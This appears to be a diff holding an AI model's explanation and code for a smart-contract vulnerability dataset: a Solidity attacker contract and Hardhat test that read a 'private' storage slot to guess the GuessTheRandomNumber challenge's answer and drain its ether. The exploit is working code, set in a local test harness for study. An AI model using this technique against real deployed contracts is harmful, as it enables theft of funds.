@@ -1,0 +1,106 @@
+The exploit itself works — the bug is purely in the test's accounting. Let me trace the balances:
+
+- `before` = attacker-contract balance = **0**
+- `attack({value: 1 ether})` sends 1 ETH **into** the attacker contract → balance 1 ETH
+- it forwards 1 ETH to the challenge → balance 0
+- challenge pays `msg.sender` (the attacker contract) **2 ETH** → balance 2 ETH
+- `after` = **2 ETH**
+
+So `after - before == 2 ether`, not 1. (The "net profit" is 1 ETH, but the balance *delta* is 2 ETH because the 1 ETH stake was injected from outside and now sits, doubled, inside the contract.) The attack succeeds; the assertion was just comparing against the wrong figure. The attacker contract is fine and needs no change.
+
+```solidity
+pragma solidity ^0.4.24;
+
+import "../dataset/bad_randomness/guess_the_random_number.sol";
+
+contract GuessTheRandomNumberAttack {
+    GuessTheRandomNumberChallenge public challenge;
+
+    function GuessTheRandomNumberAttack(address _challenge) public {
+        challenge = GuessTheRandomNumberChallenge(_challenge);
+    }
+
+    // The randomness is derived from on-chain data (blockhash, now) and stored
+    // in a private variable, but private only hides it at the Solidity level:
+    // the value still lives in storage slot 0 and can be read by anyone.
+    // The test reads it and passes it in here.
+    function attack(uint8 answer) public payable {
+        require(msg.value == 1 ether);
+        challenge.guess.value(1 ether)(answer);
+    }
+
+    function drain() public {
+        msg.sender.transfer(address(this).balance);
+    }
+
+    function() public payable {}
+}
+```
+
+```javascript
+const fs = require("fs");
+const path = require("path");
+const { expect } = require("chai");
+const { ethers, network } = require("hardhat");
+
+describe("GuessTheRandomNumberChallenge bad_randomness", function () {
+  const challengePath = path.join(
+    __dirname,
+    "../../artifacts/contracts/dataset/bad_randomness/guess_the_random_number.sol/GuessTheRandomNumberChallenge.json"
+  );
+
+  async function deployChallenge() {
+    const json = JSON.parse(fs.readFileSync(challengePath));
+    const F = await ethers.getContractFactory(json.abi, json.bytecode);
+    const c = await F.deploy({ value: ethers.parseEther("1") });
+    await c.waitForDeployment();
+    return c;
+  }
+
+  it("functional check", async function () {
+    const challenge = await deployChallenge();
+    const addr = await challenge.getAddress();
+
+    // Read the (supposedly) private answer from storage slot 0.
+    const raw = await network.provider.send("eth_getStorageAt", [addr, "0x0", "latest"]);
+    const answer = Number(BigInt(raw) & 0xffn);
+
+    // Honest-style use: a user guesses with the intended API and, when correct,
+    // the contract pays out and becomes complete (balance drained to 0).
+    const [user] = await ethers.getSigners();
+    const tx = await challenge.connect(user).guess(answer, { value: ethers.parseEther("1") });
+    await expect(tx).to.not.be.reverted;
+
+    expect(await ethers.provider.getBalance(addr)).to.equal(0n);
+    expect(await challenge.isComplete()).to.equal(true);
+  });
+
+  it("exploit", async function () {
+    const challenge = await deployChallenge();
+    const addr = await challenge.getAddress();
+
+    const [attacker] = await ethers.getSigners();
+
+    const AF = await ethers.getContractFactory(
+      "contracts/llm/guess_the_random_number_attack.sol:GuessTheRandomNumberAttack"
+    );
+    const atk = await AF.deploy(addr);
+    await atk.waitForDeployment();
+    const atkAddr = await atk.getAddress();
+
+    // Attacker predicts the "random" number by reading the private storage slot.
+    const raw = await network.provider.send("eth_getStorageAt", [addr, "0x0", "latest"]);
+    const answer = Number(BigInt(raw) & 0xffn);
+
+    const before = await ethers.provider.getBalance(atkAddr);
+    await (await atk.attack(answer, { value: ethers.parseEther("1") })).wait();
+    const after = await ethers.provider.getBalance(atkAddr);
+
+    // The attacker contract staked 1 ether and the challenge paid out 2 ether
+    // to it, so its balance delta is +2 ether (a 1 ether net gain) and the
+    // victim is fully drained.
+    expect(after - before).to.equal(ethers.parseEther("2"));
+    expect(await ethers.provider.getBalance(addr)).to.equal(0n);
+  });
+});
+```
